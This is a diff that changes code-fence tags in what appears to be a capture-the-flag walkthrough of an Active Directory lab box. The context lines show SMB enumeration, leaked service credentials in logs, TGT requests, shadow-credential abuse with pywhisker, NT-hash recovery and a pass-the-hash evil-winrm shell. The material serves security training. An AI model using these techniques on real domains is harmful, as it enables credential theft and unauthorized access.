@@ -37,7 +37,7 @@ The observations in this case inform a review of directory identity and delegati
 
 ## Attack Chain Overview
 
-```
+```text
 Given creds: wallace.everette:Welcome2026@
     
 SMB share enumeration  \Logs share readable
@@ -144,7 +144,7 @@ smbclient //$TARGET/Logs -U wallace.everette%'Welcome2026@'
 
 Inside one of the log files, a **plaintext connection-context dump** is present:
 
-```
+```text
 [2026-02-09 03:00:03.125] [PID:4102] [Thread:04] VERBOSE - ConnectionContext Dump: {
   Domain: "logging.htb",
   Server: "DC01",
@@ -177,7 +177,7 @@ crackmapexec smb $TARGET -u 'svc_recovery' -p 'Em3rg3ncyPa$$2025'
 impacket-getTGT logging.htb/svc_recovery:'Em3rg3ncyPa$$2026'
 ```
 
-```
+```text
 [*] Saving ticket in svc_recovery.ccache
 ```
 
@@ -223,7 +223,7 @@ rpcclient -U "logging.htb/wallace.everette%Welcome2026@" $TARGET -c "enumdomuser
 ```
 
 Domain users observed:
-```
+```text
 toby.brynleigh
 wallace.everette
 serina.philander
@@ -254,7 +254,7 @@ python3 pywhisker/pywhisker.py \
 ```
 
 **Output (sample):**
-```
+```text
 [+] Certificate added: t9VbfvhY.pfx
 [+] PFX password: Z7teStyyJxhoRZR6tGDd
 ```
@@ -278,7 +278,7 @@ python3 gettgtpkinit.py \
 
 The tool also prints the **AS-REP session key** — keep it, we need it to decrypt the PAC and reveal the NT hash.
 
-```
+```text
 AS-REP encryption key:
 b0fed55e745ae9ffbba885d0cd7db34a16fb565a26ca1967c90b3968a7b7f0a6
 ```
@@ -299,7 +299,7 @@ python3 getnthash.py \
 ```
 
 **Recovered:**
-```
+```text
 NT Hash: 603fc24ee01a9409f83c9d1d701485c5
 ```
 
@@ -316,7 +316,7 @@ evil-winrm -i $TARGET -u 'msa_health$' -H '603fc24ee01a9409f83c9d1d701485c5'
 ```
 
 Verify:
-```
+```powershell
 *Evil-WinRM* PS> whoami
 logging\msa_health$
 ```
